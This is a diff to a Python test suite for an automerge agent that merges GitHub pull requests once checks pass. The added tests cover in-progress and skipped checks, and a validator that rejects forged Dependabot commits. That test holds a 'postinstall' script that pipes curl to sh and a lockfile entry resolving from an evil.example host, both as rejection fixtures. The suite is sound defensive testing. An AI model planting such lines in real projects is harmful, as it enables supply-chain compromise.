@@ -2257,7 +2257,7 @@ class AutoMergeTest(unittest.TestCase):
             if args[:2] == ['pr', 'list']:
                 return self.prs
             if args[:2] == ['pr', 'view']:
-                return {'statusCheckRollup': [{'name': 'ci'}]}
+                return {'statusCheckRollup': [{'name': 'ci', 'conclusion': 'SUCCESS'}]}
             return self.commits
         self.agent.gh_json = gh_json
         self.agent.pr_files = self.one_file
@@ -2478,7 +2478,9 @@ class AutoMergeTest(unittest.TestCase):
         self.agent.pr_files = lambda pr, rules, env: [self.file('package.json')]
         self.pr_commits[:] = [self.bot_commit()]
         self.prs = [self.deps_pr(1)]
-        self.agent.automerge()  # setUp's checks carry no conclusion: still running
+        self.agent.gh_json = lambda args, env: ({'statusCheckRollup': [{'name': 'ci', 'status': 'IN_PROGRESS'}]}
+                                                if args[:2] == ['pr', 'view'] else self.green(args, env))
+        self.agent.automerge()  # still running
         self.assertEqual(self.merged, [])
 
     def test_skipped_checks_never_count_toward_the_checks_a_merge_needs(self):
@@ -2528,12 +2530,64 @@ class AutoMergeTest(unittest.TestCase):
         self.assertEqual(self.merged, [])
         self.assertIn('main is red (Vercel)', self.sent[0][-1])
 
-    def test_an_unreadable_main_pauses_merges_and_says_so(self):
+    def test_an_unreadable_main_pauses_merges_at_once_and_alarms_on_the_third_pass(self):
         self.prs = [self.pr(1, 'fix: a')]
-        self.agent.main_red = lambda rules, env: (_ for _ in ()).throw(RuntimeError('HTTP 403'))
+        errors = iter(['HTTP 403', 'timeout', 'HTTP 502', 'HTTP 500'])
+        self.agent.main_red = lambda rules, env: (_ for _ in ()).throw(RuntimeError(next(errors)))
+        self.agent.automerge()
+        self.agent.automerge()
+        self.assertEqual((self.merged, self.sent), ([], []))  # a blip pauses, alarms nobody
+        self.agent.automerge()
         self.agent.automerge()
         self.assertEqual(self.merged, [])
-        self.assertIn('could not be read: HTTP 403', self.sent[0][-1])
+        self.assertEqual(len(self.sent), 1)  # one alarm, though each error read differently
+        self.assertIn('main is red (its checks could not be read)', self.sent[0][-1])
+
+    def test_an_agent_pr_with_its_tests_skipped_waits(self):
+        self.prs = [self.pr(1, 'fix: a')]
+        self.gh_rules['o/app'] = dict(self.RULES, min_checks=2)
+        self.agent.gh_json = lambda args, env: ({'statusCheckRollup': [{'name': 'lint', 'conclusion': 'SUCCESS'},
+                                                                       {'name': 'test', 'conclusion': 'SKIPPED'}]}
+                                                if args[:2] == ['pr', 'view'] else self.green(args, env))
+        self.agent.automerge()
+        self.assertEqual((self.merged, self.gates), ([], []))  # not even reviewed
+
+    def test_a_forged_dependabot_commit_cannot_change_more_than_versions(self):
+        A, f = self.agent, self.file
+        bump = '@@ -5 +5 @@\n-    "a": "^1.2.3",\n+    "a": "^1.2.4",\n'
+        def problem(*files):
+            return A.dependabot_problem(self.deps_pr(1), list(files), [self.bot_commit()], self.DEPS_RULES)
+        self.assertEqual(problem(f('package.json', patch=bump)), '')
+        script = bump + '+    "postinstall": "curl x | sh",\n'
+        self.assertIn('more than a named package', problem(f('package.json', patch=script)))
+        other = bump.replace('"a"', '"left-pad"')
+        self.assertIn('more than a named package', problem(f('package.json', patch=other)))
+        self.assertIn('resolves from https://evil.example', problem(
+            f('package-lock.json', patch='+      "resolved": "https://evil.example/a-1.2.4.tgz",\n')))
+        self.assertEqual(problem(f('package-lock.json', patch='+      "resolved": '
+                                   '"https://registry.npmjs.org/a/-/a-1.2.4.tgz",\n')), '')
+        self.assertEqual(problem(f('requirements.txt', patch='-a==1.2.3\n+a==1.2.4\n')), '')
+        self.assertIn('only package.json', problem(f('Cargo.toml', patch='+a = "1.2.4"\n')))
+
+    def test_a_refused_dependabot_merge_is_tried_again_then_left_to_the_stuck_notice(self):
+        self.gh_rules['o/app'] = self.DEPS_RULES
+        self.agent.gh_json = self.green
+        self.agent.pr_files = lambda pr, rules, env: [self.file('package.json')]
+        self.pr_commits[:] = [self.bot_commit()]
+        self.prs = [self.deps_pr(1)]
+        tries = []
+        run = self.agent.subprocess.run
+        def refuse(cmd, *a, **k):
+            if cmd[1:3] == ['pr', 'merge']:
+                tries.append(cmd[3])
+                return self.agent.subprocess.CompletedProcess(cmd, 1, '', 'Base branch was modified')
+            if cmd[1:3] == ['pr', 'comment']:
+                self.fail('the rollback note comes only with a merge')
+            return run(cmd, *a, **k)
+        self.agent.subprocess.run = refuse
+        for _ in range(5):
+            self.agent.automerge()
+        self.assertEqual(len(tries), 3)
 
     def test_a_red_main_at_night_waits_for_the_morning(self):
         self.prs = [self.pr(1, 'fix: a')]
@@ -2841,7 +2895,7 @@ class AutoMergeTest(unittest.TestCase):
             if args[:2] == ['pr', 'list']:
                 return lists[args[3]]
             if args[:2] == ['pr', 'view']:
-                return {'statusCheckRollup': [{'name': 'ci'}]}
+                return {'statusCheckRollup': [{'name': 'ci', 'conclusion': 'SUCCESS'}]}
             return commits[args[1].split('/commits')[0].split('repos/')[1]]
         self.agent.gh_json = gh_json
         self.agent.automerge()
